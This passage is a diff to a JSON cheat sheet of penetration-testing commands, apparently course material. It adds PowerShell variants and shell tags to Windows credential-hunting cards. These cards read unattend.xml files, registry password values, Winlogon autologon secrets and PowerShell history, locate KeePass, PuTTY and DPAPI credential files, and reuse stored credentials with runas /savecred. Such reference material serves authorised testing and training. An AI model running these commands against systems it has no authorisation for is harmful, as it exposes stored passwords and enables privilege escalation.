@@ -15497,7 +15497,7 @@
     "cmd": "net rpc group members 'Domain Admins' -U '<DOMAIN>/<USER>%<PASS>' -S $DC_IP",
     "section": "CHECK",
     "route": "Not sure",
-    "explanation": "Your user in the list = domain admin. Asked from Kali because net group /domain from an evil-winrm shell fails with 'System error 5' (the credential does not hop to the DC)",
+    "explanation": "Your user in the list = domain admin. Asked from Kali because net group /domain from an evil-winrm shell fails with 'System error 5' (the credential does not hop to the DC). Needs a password - net rpc cannot take a hash; with only a hash, read Domain Admins from BloodHound or rpcclient --pw-nt-hash",
     "env": "kali"
    },
    {
@@ -15853,15 +15853,23 @@
   "commands": [
    {
     "cmd": "dir /s /b C:\\Users\\*.txt C:\\Users\\*.ini C:\\Users\\*.xml C:\\Users\\*.config C:\\inetpub\\*.config C:\\*.bak 2>nul | findstr /v \"Microsoft Windows Packages\"",
-    "explanation": "Sweep user directories and web config paths for interesting files, filtering out the obvious system noise"
+    "explanation": "Sweep user directories and web config paths for interesting files, filtering out the obvious system noise",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "Get-ChildItem C:\\Users,C:\\inetpub -Recurse -Include *.txt,*.ini,*.xml,*.config,*.bak -File -ErrorAction SilentlyContinue | Where-Object FullName -notmatch 'Microsoft|Windows|Packages' | Select-Object -ExpandProperty FullName",
+    "explanation": "Same file sweep in PowerShell - dir /s /b is cmd syntax and fails in evil-winrm",
+    "shell": "ps"
    },
    {
     "cmd": "type C:\\unattend.xml 2>nul & type C:\\Windows\\Panther\\Unattend.xml 2>nul & type C:\\Windows\\Panther\\unattend\\Unattend.xml 2>nul",
-    "explanation": "Check every unattend.xml location - these can carry a base64-encoded local admin password"
+    "explanation": "Check every unattend.xml location - these can carry a base64-encoded local admin password",
+    "shell": "cmd"
    },
    {
-    "cmd": "reg query HKLM /f password /t REG_SZ /s 2>nul | findstr /i \"password\" & reg query HKCU /f password /t REG_SZ /s 2>nul | findstr /i \"password\"",
-    "explanation": "Search the whole registry (HKLM and HKCU) for \"password\" values - catches autologon, service and app secrets"
+    "cmd": "Get-Content C:\\unattend.xml,C:\\Windows\\Panther\\Unattend.xml,C:\\Windows\\Panther\\unattend\\Unattend.xml -ErrorAction SilentlyContinue | Select-String -Pattern 'Password|Username' -Context 0,1",
+    "explanation": "Unattend files, PowerShell form - type with & chaining is cmd only",
+    "shell": "ps"
    }
   ],
   "links": [
@@ -15925,8 +15933,19 @@
   ],
   "alternatives": [
    {
+    "cmd": "reg query HKLM /f password /t REG_SZ /s 2>nul | findstr /i \"password\" & reg query HKCU /f password /t REG_SZ /s 2>nul | findstr /i \"password\"",
+    "explanation": "Search the whole registry (HKLM and HKCU) for \"password\" values - catches autologon, service and app secrets",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "reg query HKLM /f password /t REG_SZ /s 2>$null | findstr /i password; reg query HKCU /f password /t REG_SZ /s 2>$null | findstr /i password",
+    "explanation": "reg.exe works in PowerShell; the chain is ; not & and the redirect is 2>$null",
+    "shell": "ps"
+   },
+   {
     "cmd": "reg query \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /s",
-    "explanation": "Proxy configuration, which on a corporate build sometimes carries the credential the proxy wants"
+    "explanation": "Proxy configuration, which on a corporate build sometimes carries the credential the proxy wants",
+    "shell": "cmd"
    },
    {
     "cmd": "powershell -c \"Get-WinEvent Microsoft-Windows-PowerShell/Operational | ? Id -eq 4104 | % {$_.Message}\"",
@@ -15938,58 +15957,81 @@
    },
    {
     "cmd": "type %APPDATA%\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt",
-    "explanation": "The path spelled out for a cmd shell, where the PowerShell one-liner is not available"
+    "explanation": "The path spelled out for a cmd shell, where the PowerShell one-liner is not available",
+    "shell": "cmd"
    },
    {
     "cmd": "Get-ChildItem C:\\Users\\<USER>\\AppData\\Local -Include *.db,*.sqlite,*.json,*.config -File -Recurse -ErrorAction SilentlyContinue",
-    "explanation": "Application local storage. Note-taking apps, mail and chat clients keep session files and SQLite databases with credentials in them"
+    "explanation": "Application local storage. Note-taking apps, mail and chat clients keep session files and SQLite databases with credentials in them",
+    "shell": "ps"
    },
    {
     "cmd": "Get-ChildItem C:\\Users\\Public -Recurse -Include *.vbs,*.ps1,*.bat,*.cmd -ErrorAction SilentlyContinue",
-    "explanation": "Scripts left somewhere world-readable, and the ones scheduled tasks call. Hard-coded passwords live here"
+    "explanation": "Scripts left somewhere world-readable, and the ones scheduled tasks call. Hard-coded passwords live here",
+    "shell": "ps"
    },
    {
     "cmd": "type C:\\Users\\Public\\Scripts\\*.* ; Get-ChildItem C:\\Users\\Public -Recurse -Include *.vbs,*.ps1,*.bat",
-    "explanation": "Scripts left in a world-readable place, and the ones scheduled tasks call. Hard-coded passwords live here"
+    "explanation": "Scripts left in a world-readable place, and the ones scheduled tasks call. Hard-coded passwords live here",
+    "shell": "ps"
    },
    {
     "cmd": "Get-ChildItem -Path C:\\Users\\ -Include *.txt,*.pdf,*.xls,*.xlsx,*.doc,*.docx -File -Recurse -ErrorAction SilentlyContinue",
-    "explanation": "The document sweep across every profile - the course path for credentials written down rather than stored"
+    "explanation": "The document sweep across every profile - the course path for credentials written down rather than stored",
+    "shell": "ps"
    },
    {
     "cmd": "type C:\\Users\\Public\\Transcripts\\*.txt",
-    "explanation": "PowerShell transcription, if it is on. Script Block Logging leaves the same content in event 4104"
+    "explanation": "PowerShell transcription, if it is on. Script Block Logging leaves the same content in event 4104",
+    "shell": "cmd"
    },
    {
     "cmd": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v DefaultPassword",
-    "explanation": "Winlogon autologon DefaultPassword - occasionally cleartext"
+    "explanation": "Winlogon autologon DefaultPassword - occasionally cleartext",
+    "shell": "cmd"
    },
    {
     "cmd": "cmdkey /list",
-    "explanation": "List stored credentials - pair a hit with runas /savecred"
+    "explanation": "List stored credentials - pair a hit with runas /savecred",
+    "shell": "cmd"
    },
    {
     "cmd": "runas /savecred /user:admin cmd.exe",
-    "explanation": "Use a stored credential to spawn a shell as that user without knowing its password"
+    "explanation": "Use a stored credential to spawn a shell as that user without knowing its password",
+    "shell": "cmd"
    },
    {
     "cmd": "findstr /si password *.xml *.ini *.txt *.config *.cfg",
-    "explanation": "Recursive findstr for \"password\" across common config/text extensions in the current directory"
+    "explanation": "Recursive findstr for \"password\" across common config/text extensions in the current directory",
+    "shell": "cmd"
    },
    {
     "cmd": "dir /s /b C:\\*.kdbx C:\\*.ppk C:\\*.rdp C:\\*.config C:\\*.ini 2>nul",
-    "explanation": "Hunt for KeePass databases, PuTTY keys, RDP files and configs across C:\\"
+    "explanation": "Hunt for KeePass databases, PuTTY keys, RDP files and configs across C:\\",
+    "shell": "cmd"
    },
    {
     "cmd": "reg query HKLM /f password /t REG_SZ /s 2>nul | findstr /i password",
-    "explanation": "Search HKLM only for \"password\" values"
+    "explanation": "Search HKLM only for \"password\" values",
+    "shell": "cmd"
    },
    {
     "cmd": "dir /s /b C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Credentials\\* 2>nul",
-    "explanation": "Locate DPAPI credential blob files - decrypt them via the DPAPI card"
+    "explanation": "Locate DPAPI credential blob files - decrypt them via the DPAPI card",
+    "shell": "cmd"
    }
   ],
-  "seeAlso": null
+  "seeAlso": null,
+  "shells": [
+   {
+    "id": "cmd",
+    "label": "cmd · RDP / rev shell"
+   },
+   {
+    "id": "ps",
+    "label": "PowerShell · evil-winrm"
+   }
+  ]
  },
  {
   "id": "v3-sa-39",
